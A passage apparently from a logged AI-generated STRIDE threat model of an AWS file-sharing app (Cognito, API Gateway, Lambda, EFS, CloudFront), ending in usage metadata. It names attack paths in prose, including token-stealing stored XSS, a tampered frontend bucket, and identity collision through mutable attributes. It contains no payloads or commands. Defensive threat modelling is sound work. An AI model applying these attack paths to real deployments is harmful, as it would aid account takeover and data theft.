leakage through listing and search\",\n      \"components\": [\"File Manager Function\", \"EFS Access Point\", \"API Handler Function\"],\n      \"description\": \"All users share one file system behind one access point, so listing or search operations in the File Manager Function that are not strictly scoped to the caller's directory reveal other users' file names, directory structures, and sizes even where contents are protected. Gains: disclosure of sensitive metadata and precise targets for the traversal, IDOR, and symlink attacks above.\",\n      \"stride\": [\"Information Disclosure\"]\n    },\n    {\n      \"name\": \"Over-privileged Cognito Identity Pool authenticated role\",\n      \"components\": [\"Cognito Identity Pool\", \"API Gateway REST API\", \"Web Source Bucket\", \"EFS Service\"],\n      \"description\": \"The Cognito Identity Pool issues temporary AWS credentials to any authenticated user, and those tokens are extractable from the browser. If the authenticated role is scoped broadly, for example EFS, KMS, or S3 including the Web Source Bucket, the user calls AWS APIs directly, bypassing the API Gateway REST API and all Lambda authorization logic. Gains: direct data-plane access the application never intended to grant.\",\n      \"stride\": [\"Elevation of Privilege\", \"Information Disclosure\"]\n    },\n    {\n      \"name\": \"Ambiguous API Gateway authentication design: identity-pool SigV4 versus user-pool JWT\",\n      \"components\": [\"API Gateway REST API\", \"Cognito Identity Pool\", \"API Handler Function\", \"CloudFront Distribution\"],\n      \"description\": \"The diagram shows both the Cognito Identity Pool and IAM roles feeding the API Gateway REST API, and several threats in this model hinge on which path is real, so this assumption must be pinned down. If the API accepts SigV4-signed calls from the identity pool's role, the execute-api resource policy must restrict invocation to that authenticated role and unauthenticated identities must be disabled, or any AWS principal invokes the API Handler Function directly. Gains: authentication and authorization bypass of the entire application path.\",\n      \"stride\": [\"Spoofing\", \"Elevation of Privilege\"]\n    },\n    {\n      \"name\": \"Per-user identity keyed on mutable Cognito attributes\",\n      \"components\": [\"Cognito User Pool\", \"API Handler Function\", \"File Manager Function\"],\n      \"description\": \"If per-user directories are derived from mutable attributes like email or preferred_username instead of the immutable sub claim, a user edits the attribute in the Cognito User Pool to collide with a victim's directory. The API Handler Function then computes the victim's path for the attacker's requests and the File Manager Function operates on the victim's files. Gains: read and write access to another user's data under a legitimate, verified identity.\",\n      \"stride\": [\"Spoofing\", \"Elevation of Privilege\", \"Information Disclosure\"]\n    },\n    {\n      \"name\": \"Open self-registration or account takeover in the Cognito User Pool\",\n      \"components\": [\"Cognito User Pool\", \"Cognito Identity Pool\", \"API Gateway REST API\"],\n      \"description\": \"If the user pool allows open self-registration with a weak password policy or unverified email attributes, an attacker registers a legitimate identity or resets a victim's password and receives valid JWTs that the API Gateway Cognito authorizer accepts. Gains: authenticated access as a trusted user, unlocking every authenticated-user threat in this model.\",\n      \"stride\": [\"Spoofing\", \"Elevation of Privilege\"]\n    },\n    {\n      \"name\": \"JWT validation weaknesses at the Cognito authorizer\",\n      \"components\": [\"Cognito User Pool\", \"API Gateway REST API\", \"API Handler Function\"],\n      \"description\": \"If the API Gateway Cognito authorizer is bound to the wrong audience or app client, or the API Handler Function performs its own flawed token validation, tokens from a different user pool, an unintended app client, or expired sessions are accepted. Gains: authentication bypass under an arbitrary or stale identity.\",\n      \"stride\": [\"Spoofing\", \"Elevation of Privilege\"]\n    },\n    {\n      \"name\": \"Stored XSS in file listings stealing Cognito tokens\",\n      \"components\": [\"CloudFront Distribution\", \"Web Source Bucket\", \"Cognito User Pool\", \"API Gateway REST API\", \"File System Data\"],\n      \"description\": \"The web client served from the Web Source Bucket renders file names and directory listings returned from EFS, so a user stores a file whose name carries an HTML or script payload that executes in another user's browser when the listing is displayed. The script harvests the Cognito tokens held in the browser and replays them against the API Gateway REST API. Gains: session hijack of any user who views the malicious entry.\",\n      \"stride\": [\"Tampering\", \"Spoofing\", \"Elevation of Privilege\"]\n    },\n    {\n      \"name\": \"Inline rendering of user-uploaded content from the trusted domain\",\n      \"components\": [\"File Manager Function\", \"API Gateway REST API\", \"CloudFront Distribution\", \"File System Data\"],\n      \"description\": \"Downloads returned with attacker-controlled Content-Type or Content-Disposition headers let a user's uploaded HTML or SVG execute in the application's own origin context, or let the trusted domain host malware. This is distinct from the filename-XSS vector because the file content itself is the payload. Gains: stored XSS and highly credible malware distribution.\",\n      \"stride\": [\"Tampering\", \"Spoofing\", \"Elevation of Privilege\"]\n    },\n    {\n      \"name\": \"CloudFront edge caching of authenticated API responses\",\n      \"components\": [\"CloudFront Distribution\", \"API Gateway REST API\", \"File System Data\"],\n      \"description\": \"If the CloudFront Distribution's cache policy in front of the API Gateway REST API does not vary on the Authorization header or Cognito token, file listings and downloads returned for one user are cached at the edge and served cross-user. Gains: disclosure of other tenants' file contents and metadata with no exploit beyond shared cache keys.\",\n      \"stride\": [\"Information Disclosure\"]\n    },\n    {\n      \"name\": \"Tampering with the Web Source Bucket to serve a malicious frontend\",\n      \"components\": [\"Web Source Bucket\", \"CloudFront Distribution\", \"Cognito User Pool\"],\n      \"description\": \"If the bucket policy allows public writes or the CloudFront origin access control is misconfigured, an attacker uploads a modified JavaScript bundle that the CloudFront Distribution serves to every visitor. The injected code harvests Cognito ID and access tokens from all users. Gains: mass token theft plus a durable foothold in the client.\",\n      \"stride\": [\"Tampering\", \"Spoofing\", \"Information Disclosure\"]\n    },\n    {\n      \"name\": \"Resource-exhaustion denial of service against the shared EFS and Lambda backend\",\n      \"components\": [\"File Manager Function\", \"EFS Service\", \"File System Data\", \"API Gateway REST API\", \"API Handler Function\"],\n      \"description\": \"Authenticated users can upload without bound and EFS grows automatically with no default quota, so storage quotas must be explicitly enabled or unbounded uploads fill the File System Data and fail every tenant's writes. Separately, without AWS WAF, per-method throttling, or an execute-api resource policy restricting invocation to the CloudFront distribution, an attacker floods listing and upload endpoints to exhaust Lambda concurrency or hits the API directly. Gains: tenant-wide denial of service and cost amplification.\",\n      \"stride\": [\"Denial of Service\"]\n    },\n    {\n      \"name\": \"Repudiation: EFS data-plane actions are unattributable\",\n      \"components\": [\"API Gateway REST API\", \"API Handler Function\", \"File Manager Function\", \"EFS Service\"],\n      \"description\": \"EFS data-plane reads and writes through the mount are invisible to CloudTrail, and every operation runs under the single access-point POSIX identity, so storage-side telemetry cannot attribute an action to a user. Attribution rests entirely on API Gateway access logging and Lambda logs keyed to the verified Cognito identity; without them, a user can delete or alter other users' files with no record. Gains: unattributable destruction of shared data and no evidence trail for investigation.\",\n      \"stride\": [\"Repudiation\", \"Tampering\"]\n    },\n    {\n      \"name\": \"Blast radius of the File Manager Function: over-privileged role and broad VPC egress\",\n      \"components\": [\"File Manager Function\", \"EFS Service\", \"EFS Mount Target 1\", \"EFS Mount Target 2\"],\n      \"description\": \"The File Manager Function's role needs only narrow elasticfilesystem mount and describe permissions bound by the access-point condition, plus VPC reachability to the mount targets; if it is granted elasticfilesystem:* or broad S3 and KMS rights, any code-execution or SSRF bug in it becomes infrastructure-level compromise. Its security group must likewise restrict egress to the EFS Mount Targets, or code execution pivots laterally to other VPC workloads. Gains: pivot from a file-data bug to reconfiguring EFS and attacking the wider VPC.\",\n      \"stride\": [\"Elevation of Privilege\"]\n    }\n  ]\n}\n```",
+   "usage": {
+    "completion_tokens": 22066,
+    "prompt_tokens": 4346,
+    "total_tokens": 26412,
+    "completion_tokens_details": {
+     "accepted_prediction_tokens": null,
+     "audio_tokens": null,
+     "reasoning_tokens": 19028,
+     "rejected_prediction_tokens": null
+    },
+    "prompt_tokens_details": {
+     "audio_tokens": null,
+     "cached_tokens": 4288
+    },
+    "prompt_cache_hit_tokens": 4288,
+    "prompt_cache_miss_tokens": 58,
+    "reasoning_tokens": 19028
+   },
+   "finish": "stop"
+  }
+ ]
+}
